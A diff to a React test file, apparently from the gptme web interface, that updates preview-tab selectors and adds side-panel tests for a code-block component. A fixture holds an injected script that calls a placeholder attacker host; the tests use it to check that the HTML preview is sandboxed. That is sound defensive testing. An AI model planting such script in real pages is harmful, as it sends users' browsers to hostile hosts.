@@ -4,6 +4,8 @@ import { TabbedCodeBlock } from '../TabbedCodeBlock';
 import * as smd from '@/utils/smd';
 import { customRenderer } from '@/utils/markdownRenderer';
 import { processNestedCodeBlocks } from '@/utils/markdownUtils';
+import { attachToolBlockPanelOpener } from '@/utils/toolBlockPanel';
+import { rightSidebarActiveTab$, selectedToolBlock$ } from '@/stores/sidebar';
 
 const HTML = '<script>fetch("https://attacker.example/")</script><h1>Hi</h1>';
 
@@ -41,7 +43,7 @@ describe('TabbedCodeBlock HTML preview', () => {
 
   it('opens as a static preview with an empty sandbox', () => {
     render(block(HTML));
-    fireEvent.click(screen.getByRole('button', { name: /preview/i }));
+    fireEvent.click(screen.getByRole('tab', { name: /preview/i }));
 
     expect(frame().getAttribute('sandbox')).toBe('');
     expect(frame().getAttribute('srcdoc')).toContain('Content-Security-Policy');
@@ -49,7 +51,7 @@ describe('TabbedCodeBlock HTML preview', () => {
 
   it('runs scripts only after the explicit click, and asks again for new content', () => {
     const { rerender } = render(block(HTML));
-    fireEvent.click(screen.getByRole('button', { name: /preview/i }));
+    fireEvent.click(screen.getByRole('tab', { name: /preview/i }));
     fireEvent.click(runButton()!);
 
     expect(frame().getAttribute('sandbox')).toBe('allow-scripts');
@@ -72,7 +74,7 @@ describe('TabbedCodeBlock markdown preview nested fences', () => {
         code={document.createElement('code')}
       />
     );
-    fireEvent.click(screen.getByRole('button', { name: /preview/i }));
+    fireEvent.click(screen.getByRole('tab', { name: /preview/i }));
     const preview = container.querySelector('.preview-content');
     await waitFor(() => expect(preview).toHaveTextContent('After the report.'));
     expect(preview!.querySelectorAll('pre')).toHaveLength(1);
@@ -96,7 +98,7 @@ describe('TabbedCodeBlock markdown preview nested fences', () => {
         smd.parser_write(parser, processNestedCodeBlocks(message).processedContent);
         smd.parser_end(parser);
       });
-      fireEvent.click(screen.getByRole('button', { name: /preview/i }));
+      fireEvent.click(screen.getByRole('tab', { name: /preview/i }));
 
       const preview = container.querySelector('.preview-content');
       await waitFor(() => expect(preview).toHaveTextContent('After the report.'));
@@ -128,7 +130,7 @@ describe('TabbedCodeBlock preview height cap', () => {
       code={document.createElement('code')}
     />
   );
-  const openPreview = () => fireEvent.click(screen.getByRole('button', { name: /preview/i }));
+  const openPreview = () => fireEvent.click(screen.getByRole('tab', { name: /preview/i }));
 
   it('gives a short markdown preview no toggle, fade or bottom padding', () => {
     const { container } = render(mdBlock(markdown(3)));
@@ -225,5 +227,63 @@ describe('TabbedCodeBlock preview height cap', () => {
 
     expect(frame()).toHaveClass('inline-preview-frame');
     expect(frame()).not.toHaveClass('min-h-[450px]');
+  });
+});
+
+describe('TabbedCodeBlock open in side panel (gptme/gptme#6581)', () => {
+  const mount = (ctx: { inlineToolBlocks?: boolean }, host = true) => {
+    const outer = document.createElement('div');
+    if (host) outer.setAttribute('data-tool-panel-host', '');
+    const root = document.createElement('div');
+    outer.appendChild(root);
+    document.body.appendChild(outer);
+    const detach = attachToolBlockPanelOpener(root, () => ({
+      conversationId: 'c1',
+      messageIndex: 3,
+      ...ctx,
+    }));
+    const utils = render(
+      <TabbedCodeBlock
+        language="markdown"
+        codeText={'# Report'}
+        code={document.createElement('code')}
+      />,
+      { container: root }
+    );
+    return { ...utils, cleanup: () => (detach(), outer.remove()) };
+  };
+
+  afterEach(() => selectedToolBlock$.set(null));
+
+  it('opens the block in the panel with its source and message', () => {
+    const { cleanup } = mount({});
+    fireEvent.click(screen.getByRole('button', { name: 'Open in side panel' }));
+
+    expect(selectedToolBlock$.get()).toEqual({
+      conversationId: 'c1',
+      messageIndex: 3,
+      blockIndex: -1,
+      lang: 'markdown',
+      text: '# Report',
+    });
+    expect(rightSidebarActiveTab$.get()).toBe('step');
+    cleanup();
+  });
+
+  it('has no button where the message already lives in the panel', () => {
+    const { cleanup } = mount({ inlineToolBlocks: true });
+    expect(screen.queryByRole('button', { name: 'Open in side panel' })).not.toBeInTheDocument();
+    cleanup();
+  });
+
+  it('has no button outside a layout that hosts the panel', () => {
+    const { cleanup } = mount({}, false);
+    expect(screen.queryByRole('button', { name: 'Open in side panel' })).not.toBeInTheDocument();
+    cleanup();
+  });
+
+  it('has no button outside a chat message', () => {
+    render(block(HTML));
+    expect(screen.queryByRole('button', { name: 'Open in side panel' })).not.toBeInTheDocument();
   });
 });
